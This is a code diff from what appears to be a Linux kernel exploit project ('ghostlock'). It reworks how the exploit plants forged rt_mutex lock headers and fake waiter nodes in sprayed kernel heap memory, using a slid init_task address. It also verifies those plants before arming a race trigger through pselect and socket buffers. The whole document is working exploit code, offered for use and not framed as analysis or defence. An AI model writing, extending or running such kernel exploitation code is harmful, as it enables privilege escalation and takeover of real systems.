@@ -397,8 +397,8 @@ namespace ghostlock::route {
         const auto img_span = profile::detected_image_span();
         bool lockslot_ok = lockzero_target_enabled();
         uintptr_t lockslot = 0;
+        const uintptr_t sbase = session::g_exploit_session.heap.current.base;
         if (lockslot_ok) {
-            const uintptr_t sbase = session::g_exploit_session.heap.current.base;
             /* pass6.1, trial-1 H1: zero-check every candidate slot's payload
              * source windows before it is deposited (the kernel-side landing is
              * per-4K-page and unverified - DIAGNOSIS6.md §2). Nonzero =>
@@ -406,12 +406,13 @@ namespace ghostlock::route {
              * fresh slot; bounded attempts, then a fail-closed abort - never
              * proceed with a non-zero slot. */
             uintptr_t last_slot = 0;
-            /* pass6.5 (DIAGNOSIS10 §3): the slot window carries the planted
-             * rt_mutex header and must MATCH it (the old zero-window contract
-             * is superseded: the plant is the image the walk consumes). The
-             * active landing delta derives from the heap fields
-             * (fake_w0 = base + delta + W0_OFF); the expected image comes
-             * from the same builder the planter used. */
+            /* pass6.5/6.6 (DIAGNOSIS10 §3, DIAGNOSIS11 §3): the slot window
+             * carries the planted rt_mutex header + canary tail and must
+             * MATCH the plant image (the old zero-window contract is
+             * superseded). The active landing delta derives from the heap
+             * fields (fake_w0 = base + delta + W0_OFF); the expected image
+             * comes from the same builder the planter used, and the canary
+             * surface is verified field-precisely. */
             const long long plant_delta =
                     static_cast<long long>(
                             session::g_exploit_session.heap.current.fake_w0 -
@@ -425,31 +426,36 @@ namespace ghostlock::route {
                          attack::kSprayLockSlotStride) &
                         (attack::kSprayLockSlotRotation - 1u));
             };
-            const auto header_for = [sbase](std::uintptr_t slot,
-                                            unsigned char *out) {
-                const memory::RtMutexHeaderSpec spec{
-                        attack::rt_mutex_node_va(
-                                sbase,
-                                static_cast<uint32_t>(
-                                        ((slot - sbase -
-                                          attack::kSprayLockAreaBase) /
-                                         attack::kSprayLockSlotStride) &
-                                        (attack::kSprayLockSlotRotation - 1u))),
-                        0};
-                (void) memory::build_rt_mutex_header(
-                        {reinterpret_cast<std::byte *>(out),
-                         memory::kRtMutexHeaderBytes},
-                        spec);
+            const auto plant_spec_for =
+                    [sbase, plant_delta](std::uintptr_t lock_va,
+                                         std::uintptr_t node_va) {
+                return memory::RtMutexPlantSpec{
+                        sbase, lock_va, node_va, node_va,
+                        static_cast<uintptr_t>(
+                                ghostlock::profile::slide_init_task()),
+                        static_cast<uint32_t>(kernel::FAKE_WAITER_PRIO),
+                        plant_delta};
+            };
+            const auto check_plant = [pbuf](const memory::RtMutexPlantSpec &spec) {
+                memory::RtMutexPlantCheck chk{0, "ok", true};
+                for (std::size_t c = 0; c < attack::kPayloadChunks; c++) {
+                    chk = memory::check_rt_mutex_plant(
+                            {reinterpret_cast<const std::byte *>(pbuf) +
+                                     c * attack::kPayloadChunkSize,
+                             attack::kPayloadChunkSize},
+                            spec);
+                    if (!chk.ok) return chk;
+                }
+                return chk;
             };
             const auto pick = attack::pick_lock_slot(
                 [&]() -> uintptr_t { return next_lock_slot(sbase); },
                 [&](std::uintptr_t slot) -> std::size_t {
-                    unsigned char exp[memory::kRtMutexHeaderBytes];
-                    header_for(slot, exp);
-                    return attack::source_window_first_mismatch(
-                            pbuf, kernel::SKB_SEND_SIZE, plant_delta,
-                            slot - sbase, attack::kSprayLockSlotStride,
-                            exp, sizeof exp);
+                    const std::uintptr_t node =
+                            attack::rt_mutex_node_va(sbase, plant_index(slot));
+                    const memory::RtMutexPlantCheck chk =
+                            check_plant(plant_spec_for(slot, node));
+                    return chk.ok ? attack::kSlotZeroOk : chk.off;
                 },
                 [&last_slot](std::uintptr_t slot, std::size_t bad_off) {
                     last_slot = slot;
@@ -502,76 +508,47 @@ namespace ghostlock::route {
             lockslot = pick.slot;
             pr_info("pselect lock_slot_zerocheck=ok slot=%016zx\n",
                     (size_t) lockslot);
-            /* pass6.5 step 3 (DIAGNOSIS10 §4): post-plant integrity re-read
-             * before the trigger is armed. Re-read the 64 bytes at the lock
-             * and the planted waiter span from the payload image and compare
-             * with what the builder wrote; any mismatch (source-side drift,
-             * later re-stamping, a stale image) aborts the attempt with
-             * PLANT_RECYCLED instead of triggering into garbage. The
-             * kernel-side copies (page recycling, the pselect frame) have no
-             * in-code readback - that blind spot is documented, this closes
-             * the readable half. */
+            /* pass6.5/6.6 step 3 (DIAGNOSIS10 §4, DIAGNOSIS11 §3): post-plant
+             * integrity re-read before the trigger is armed. The composite
+             * check covers the lock header (+ canary tail), the planted node
+             * and the WHOLE canary surface, field-precisely; any mismatch
+             * aborts the attempt with PLANT_RECYCLED instead of triggering
+             * into garbage. The kernel-side copies (page recycling, the
+             * pselect frame) have no in-code readback - that blind spot is
+             * documented (DIAGNOSIS11 §2.4), this closes the readable half. */
             {
                 const uintptr_t node_va =
                         attack::rt_mutex_node_va(sbase, plant_index(lockslot));
-                unsigned char exp_hdr[memory::kRtMutexHeaderBytes];
-                header_for(lockslot, exp_hdr);
-                unsigned char exp_node[memory::kRtMutexWaiterNodeBytes];
-                const memory::RtMutexWaiterSpec node_spec{
-                        node_va, lockslot,
-                        static_cast<uintptr_t>(
-                                ghostlock::profile::slide_init_task()),
-                        static_cast<uint32_t>(kernel::FAKE_WAITER_PRIO)};
-                (void) memory::build_rt_mutex_waiter_node(
-                        {reinterpret_cast<std::byte *>(exp_node),
-                         memory::kRtMutexWaiterNodeBytes},
-                        node_spec);
-                unsigned char exp_legacy[memory::kRtMutexHeaderBytes];
-                const memory::RtMutexHeaderSpec legacy_spec{
-                        session::g_exploit_session.heap.current.fake_w0, 0};
-                (void) memory::build_rt_mutex_header(
-                        {reinterpret_cast<std::byte *>(exp_legacy),
-                         memory::kRtMutexHeaderBytes},
-                        legacy_spec);
-                const std::size_t bad_hdr =
-                        attack::source_window_first_mismatch(
-                                pbuf, kernel::SKB_SEND_SIZE, plant_delta,
-                                lockslot - sbase, 0x40, exp_hdr,
-                                sizeof exp_hdr);
-                const std::size_t bad_node =
-                        attack::source_window_first_mismatch(
-                                pbuf, kernel::SKB_SEND_SIZE, plant_delta,
-                                node_va - sbase, sizeof exp_node, exp_node,
-                                sizeof exp_node);
-                const std::size_t bad_legacy =
-                        attack::source_window_first_mismatch(
-                                pbuf, kernel::SKB_SEND_SIZE, plant_delta,
+                const memory::RtMutexPlantCheck chk =
+                        check_plant(plant_spec_for(lockslot, node_va));
+                if (!chk.ok) {
+                    pr_warning("PLANT_RECYCLED field=%s lock=%016zx "
+                               "off=%zu\n",
+                               chk.field, (size_t) lockslot, chk.off);
+                    pr_warning("pselect deposit_check mode=abort va=%016zx "
+                               "class=sprayed reason=plant-recycled "
+                               "name=lock\n",
+                               (size_t) lockslot);
+                    return -1;
+                }
+                /* the legacy page-base lock (multicast/TCP/fallback) keeps
+                 * its header; its node is the separately stamped W0 waiter
+                 * (byte-untouched), so only the header + canaries verify. */
+                const memory::RtMutexPlantCheck lchk = check_plant(
+                        plant_spec_for(
                                 session::g_exploit_session.heap.current
-                                        .fake_lock -
-                                        sbase,
-                                0x40, exp_legacy, sizeof exp_legacy);
-                if (bad_hdr != attack::kSlotZeroOk) {
-                    pr_warning("PLANT_RECYCLED field=lock_header lock=%016zx "
+                                        .fake_lock,
+                                0));
+                if (!lchk.ok) {
+                    pr_warning("PLANT_RECYCLED field=%s lock=%016zx "
                                "off=%zu\n",
-                               (size_t) lockslot, bad_hdr);
-                }
-                if (bad_node != attack::kSlotZeroOk) {
-                    pr_warning("PLANT_RECYCLED field=waiter_node node=%016zx "
-                               "off=%zu\n",
-                               (size_t) node_va, bad_node);
-                }
-                if (bad_legacy != attack::kSlotZeroOk) {
-                    pr_warning("PLANT_RECYCLED field=legacy_header lock=%016zx "
-                               "off=%zu\n",
+                               lchk.field,
                                (size_t) session::g_exploit_session.heap.current
                                        .fake_lock,
-                               bad_legacy);
-                }
-                if (bad_hdr != attack::kSlotZeroOk ||
-                    bad_node != attack::kSlotZeroOk ||
-                    bad_legacy != attack::kSlotZeroOk) {
+                               lchk.off);
                     pr_warning("pselect deposit_check mode=abort va=%016zx "
-                               "class=sprayed reason=plant-recycled name=lock\n",
+                               "class=sprayed reason=plant-recycled "
+                               "name=lock\n",
                                (size_t) lockslot);
                     return -1;
                 }
@@ -599,6 +576,25 @@ namespace ghostlock::route {
                 lockslot_ok
                     ? lockslot
                     : session::g_exploit_session.heap.current.fake_lock;
+        /* pass6.6 (DIAGNOSIS11 §4): stash the armed plant identity for the
+         * consumer's atomic-arm re-read and the ARM_TIMING deltas. Static
+         * plant data - never part of the guard comparison set. */
+        {
+            const auto plant_index = [sbase](std::uintptr_t slot) {
+                return static_cast<uint32_t>(
+                        ((slot - sbase - attack::kSprayLockAreaBase) /
+                         attack::kSprayLockSlotStride) &
+                        (attack::kSprayLockSlotRotation - 1u));
+            };
+            const uintptr_t stash_node =
+                    (lockslot_ok && lockslot != 0)
+                            ? attack::rt_mutex_node_va(sbase,
+                                                       plant_index(lockslot))
+                            : 0;
+            context->race->armed_lock_slot.store(lock_word);
+            context->race->armed_lock_node.store(stash_node);
+            context->race->armed_deposit_us.store(support::trial_now_us());
+        }
 
         struct pselect_waiter_word {
             int32_t word;
